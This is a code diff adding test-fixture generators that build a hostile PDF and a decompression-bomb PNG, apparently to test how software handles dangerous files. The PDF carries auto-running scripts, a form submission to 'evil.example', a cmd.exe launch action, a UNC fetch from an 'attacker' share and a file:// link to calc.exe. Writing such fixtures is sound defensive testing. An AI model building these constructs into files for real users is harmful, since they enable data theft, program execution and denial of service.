@@ -163,3 +163,65 @@ export function makeSignaturePng() {
   for (let t = 0; t <= 1; t += 0.002) stamp(40 + t * 320, 125, 1.4); // underline
   return encodePng(width, height, rgba);
 }
+
+// ---------- Hostile files ----------
+
+/**
+ * A two-page PDF with scripts and links of every kind, as a hostile file
+ * might have: a script when the document opens (catalog /OpenAction and a
+ * named script), one when page 1 opens (/AA), links that run code, start a
+ * program, open a file on another computer (GoToR to a UNC path) or a
+ * file:// address, a form field with a keystroke script, and the harmless
+ * kinds: a web link, and a page link whose /Next chain has a script and a
+ * web link in it.
+ */
+export async function makeHostilePdf() {
+  const doc = await PDFDocument.load(await makeLabelledPdf({ pages: 2, prefix: 'Page' }));
+  const { context } = doc;
+  const [first, second] = doc.getPages();
+  const js = (code) => context.obj({ S: 'JavaScript', JS: PDFString.of(code) });
+  const uri = (address) => context.obj({ S: 'URI', URI: PDFString.of(address) });
+  doc.catalog.set(PDFName.of('OpenAction'), js('app.alert("document opened")'));
+  doc.catalog.set(PDFName.of('Names'), context.obj({
+    JavaScript: context.obj({ Names: [PDFString.of('startup'), js('app.alert("named script")')] }),
+  }));
+  first.node.set(PDFName.of('AA'), context.obj({ O: js('app.alert("page opened")') }));
+  const link = (action, rect) => context.register(context.obj({ Type: 'Annot', Subtype: 'Link', Rect: rect, A: action }));
+  const goTo = context.obj({ S: 'GoTo', D: [second.ref, 'Fit'] });
+  goTo.set(PDFName.of('Next'), context.obj([js('app.alert("next")'), uri('https://example.com/next')]));
+  const widget = context.register(context.obj({
+    Type: 'Annot', Subtype: 'Widget', Rect: [72, 400, 200, 420], FT: 'Tx',
+    AA: context.obj({ K: js('event.rc = true') }),
+  }));
+  first.node.set(PDFName.of('Annots'), context.obj([
+    link(js('this.submitForm("https://evil.example")'), [72, 72, 120, 90]),
+    link(context.obj({ S: 'Launch', F: PDFString.of('cmd.exe') }), [72, 100, 120, 118]),
+    link(context.obj({ S: 'GoToR', F: PDFString.of('\\\\attacker\\share\\x.pdf'), D: [0, 'Fit'] }), [72, 130, 120, 148]),
+    link(uri('file:///C:/Windows/System32/calc.exe'), [72, 160, 120, 178]),
+    link(uri('https://example.com/report'), [72, 190, 120, 208]),
+    link(goTo, [72, 220, 120, 238]),
+    widget,
+  ]));
+  return doc.save();
+}
+
+/**
+ * A blank PNG that is tiny as a file but huge as a picture (a
+ * "decompression bomb"): one bit per pixel, every row alike.
+ */
+export function makeHugeBlankPng(width, height) {
+  const rowBytes = Math.ceil(width / 8);
+  const raw = Buffer.alloc((rowBytes + 1) * height, 0xff);
+  for (let y = 0; y < height; y++) raw[y * (rowBytes + 1)] = 0; // filter: none
+  const header = Buffer.alloc(13);
+  header.writeUInt32BE(width, 0);
+  header.writeUInt32BE(height, 4);
+  header[8] = 1; // bit depth
+  header[9] = 0; // color type: grayscale
+  return Buffer.concat([
+    Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]),
+    pngChunk('IHDR', header),
+    pngChunk('IDAT', deflateSync(raw, { level: 9 })),
+    pngChunk('IEND', Buffer.alloc(0)),
+  ]);
+}
